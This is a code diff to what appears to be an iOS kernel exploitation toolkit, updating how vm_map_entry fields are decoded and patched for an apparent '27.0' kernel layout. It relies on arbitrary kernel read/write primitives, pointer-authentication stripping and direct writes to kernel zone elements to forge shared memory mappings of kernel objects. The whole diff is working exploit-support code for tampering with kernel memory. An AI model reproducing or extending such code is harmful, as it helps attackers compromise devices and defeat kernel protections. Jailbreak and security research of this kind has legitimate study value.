@@ -151,19 +151,28 @@ static void vm_entry_decode(const uint8_t *buf,
     memcpy(&end, buf + 0x18, sizeof(end));
 
     uint32_t unionOff = vm_entry_union_off();
-    uint32_t unionWord = 0;
-    memcpy(&unionWord, buf + unionOff, sizeof(unionWord));
-    bool isSub = ((unionWord >> 1) & 1) != 0;
-
+    bool isSub = false;
     uint64_t object = 0;
-    if (!isSub) {
-        if (vm_entry_full_object_ptr_layout()) {
-            uint64_t val = 0;
-            memcpy(&val, buf + unionOff, sizeof(val));
-            object = val & ~3ULL;
-            if (object && !is_kaddr_valid(object))
+
+    if (vm_entry_full_object_ptr_layout()) {
+        // 27.0: entry+0x28 is a 64-bit tagged pointer:
+        //   0 = VM_OBJECT_NULL (unfaulted anon), 1 = kernel_object sentinel,
+        //   tag 0 = vm_object*, tag 3 = submap | 3.
+        uint64_t raw = 0;
+        memcpy(&raw, buf + unionOff, sizeof(raw));
+        uint64_t tag = raw & 3ULL;
+        if (tag == 3) {
+            isSub = true;
+        } else if (tag == 0 && raw != 0) {
+            object = raw & ~3ULL;
+            if (!is_kaddr_valid(object))
                 object = xpaci(object);
-        } else {
+        }
+    } else {
+        uint32_t unionWord = 0;
+        memcpy(&unionWord, buf + unionOff, sizeof(unionWord));
+        isSub = ((unionWord >> 1) & 1) != 0;
+        if (!isSub) {
             uint32_t packed = 0;
             memcpy(&packed, buf + off_vm_map_entry_vme_object_or_delta,
                    sizeof(packed));
@@ -177,9 +186,12 @@ static void vm_entry_decode(const uint8_t *buf,
         }
     }
 
+    // Raw alias/offset word: low 12 bits alias, high bits hold the object
+    // offset directly in bytes (& ~0xfff), matching lara's verified 27.0
+    // layout and the kernel's VME_OFFSET((word) << 12) semantics.
     uint64_t aliasWord = 0;
     memcpy(&aliasWord, buf + off_vm_map_entry_vme_alias, sizeof(aliasWord));
-    uint64_t vme_offset_raw = (aliasWord >> 12) & ((1ULL << 52) - 1);
+    uint64_t objectOffset = aliasWord & ~0xFFFULL;
 
     uint32_t flags = 0;
     memcpy(&flags, buf + vm_entry_flags_off(), sizeof(flags));
@@ -187,9 +199,14 @@ static void vm_entry_decode(const uint8_t *buf,
     if (startOut) *startOut = start;
     if (endOut) *endOut = end;
     if (isSubmapOut) *isSubmapOut = isSub;
-    if (protectionOut) *protectionOut = (flags >> 7) & 0x7;
+    if (protectionOut) {
+        // 27.0 flags moved: prot bits 4..6, maxprot bits 8..11.
+        *protectionOut = vm_entry_full_object_ptr_layout()
+            ? ((flags >> 4) & 0x7)
+            : ((flags >> 7) & 0x7);
+    }
     if (objectOut) *objectOut = object;
-    if (objectOffsetOut) *objectOffsetOut = VME_OFFSET(vme_offset_raw);
+    if (objectOffsetOut) *objectOffsetOut = objectOffset;
 }
 
 struct VMObject vm_get_object(uint64_t map, uint64_t address)
@@ -273,6 +290,20 @@ static uint64_t vm_find_copy_entry(uint64_t namedEntry,
 {
     if (!is_kaddr_valid(namedEntry)) return 0;
 
+    // Verified 27.0 layout (lara-f2, 24A435): named_entry+0x10 is backing.copy,
+    // and vm_map_copy+0x00 is the first vm_map_entry* (not +0x20, which is the
+    // copy size). Use it first so a valid entry is found in two reads.
+    if (vm_entry_full_object_ptr_layout()) {
+        uint64_t copy = kread_ptr(namedEntry + off_vm_named_entry_backing_copy);
+        if (is_kaddr_valid(copy)) {
+            uint64_t entry = kread_ptr(copy + 0x00);
+            if (is_kaddr_valid(entry)) {
+                if (copyOut) *copyOut = copy;
+                return entry;
+            }
+        }
+    }
+
     uint8_t namedBuf[0x40] = {0};
     uint64_t namedErrors = krw_op_error_count();
     kreadbuf(namedEntry, namedBuf, sizeof(namedBuf));
@@ -282,7 +313,7 @@ static uint64_t vm_find_copy_entry(uint64_t namedEntry,
         off_vm_named_entry_backing_copy, 0x10, 0x8, 0x18, 0x20, 0x28, 0x30, 0x38
     };
     const uint32_t copyOffsets[] = {
-        off_vm_named_entry_size, 0x20, 0x8, 0x0, 0x28, 0x30, 0x18, 0x38, 0x40, 0x10
+        0x00, 0x20, 0x8, 0x28, 0x30, 0x18, 0x38, 0x40, 0x10
     };
 
     for (size_t i = 0; i < sizeof(namedOffsets) / sizeof(namedOffsets[0]); i++) {
@@ -413,16 +444,29 @@ static struct VMShmem vm_create_shmem_with_object_len(struct VMObject *object, u
     }
 
     uint32_t unionOff = vm_entry_union_off();
-    uint32_t unionWord = 0, flags = 0;
-    memcpy(&unionWord, entryBuf + unionOff, sizeof(unionWord));
+    uint32_t flags = 0;
     memcpy(&flags, entryBuf + flagsOff, sizeof(flags));
-    bool isSub = ((unionWord >> 1) & 1) != 0;
-    bool isKernelObject = ((flags >> 31) & 1) != 0;
-    if (isKernelObject || isSub) {
-        printf("[%s:%d] Entry cannot be a submap or kernel object\n", __FUNCTION__, __LINE__);
-        mach_port_deallocate(mach_task_self_, memoryObject);
-        mach_vm_deallocate(mach_task_self_, localAddr, roundedSize);
-        return shmem;
+    if (vm_entry_full_object_ptr_layout()) {
+        uint64_t raw = 0;
+        memcpy(&raw, entryBuf + unionOff, sizeof(raw));
+        if (raw == 0 || (raw & 3ULL) != 0) {
+            printf("[%s:%d] copy entry has no direct vm_object (raw=%#llx)\n",
+                   __FUNCTION__, __LINE__, (unsigned long long)raw);
+            mach_port_deallocate(mach_task_self_, memoryObject);
+            mach_vm_deallocate(mach_task_self_, localAddr, roundedSize);
+            return shmem;
+        }
+    } else {
+        uint32_t unionWord = 0;
+        memcpy(&unionWord, entryBuf + unionOff, sizeof(unionWord));
+        bool isSub = ((unionWord >> 1) & 1) != 0;
+        bool isKernelObject = ((flags >> 31) & 1) != 0;
+        if (isKernelObject || isSub) {
+            printf("[%s:%d] Entry cannot be a submap or kernel object\n", __FUNCTION__, __LINE__);
+            mach_port_deallocate(mach_task_self_, memoryObject);
+            mach_vm_deallocate(mach_task_self_, localAddr, roundedSize);
+            return shmem;
+        }
     }
 
     // Account for the extra reference the patched copy entry below is about to
@@ -457,8 +501,11 @@ static struct VMShmem vm_create_shmem_with_object_len(struct VMObject *object, u
 
     uint64_t aliasWord = 0;
     memcpy(&aliasWord, entryBuf + aliasOff, sizeof(aliasWord));
+    // The alias/offset word stores the object offset directly in bytes with
+    // the low 12 alias bits preserved (verified 27.0 layout; old <<12 stored a
+    // 4096x-too-large offset and broke non-zero-offset pages).
     aliasWord = (aliasWord & 0xFFFULL) |
-                ((object->objectOffset & ((1ULL << 52) - 1)) << 12);
+                (object->objectOffset & ~0xFFFULL);
     memcpy(entryBuf + aliasOff, &aliasWord, sizeof(aliasWord));
 
     if (!kwrite_zone_element(nextAddr, entryBuf, writeLen)) {
@@ -539,6 +586,22 @@ bool vm_map_entry_info(uint64_t entryAddr, struct VMEntryInfo *out)
     out->offset = offset;
     out->object = isSub ? 0 : object;
     if (out->object && !is_kaddr_valid(out->object)) out->object = 0;
+    return true;
+}
+
+bool vm_map_entry_needs_fault(uint64_t vmMap, uint64_t address, uint32_t *out_prot)
+{
+    if (!vm_entry_full_object_ptr_layout()) return false;
+    uint64_t entryAddr = vm_map_find_entry(vmMap, address);
+    if (!entryAddr) return false;
+    uint32_t unionOff = vm_entry_union_off();
+    uint64_t raw = 0;
+    kreadbuf(entryAddr + unionOff, &raw, sizeof(raw));
+    if (raw != 0) return false;
+    if (out_prot) {
+        uint32_t flags = kread32(entryAddr + vm_entry_flags_off());
+        *out_prot = (flags >> 4) & 0x7;
+    }
     return true;
 }
 
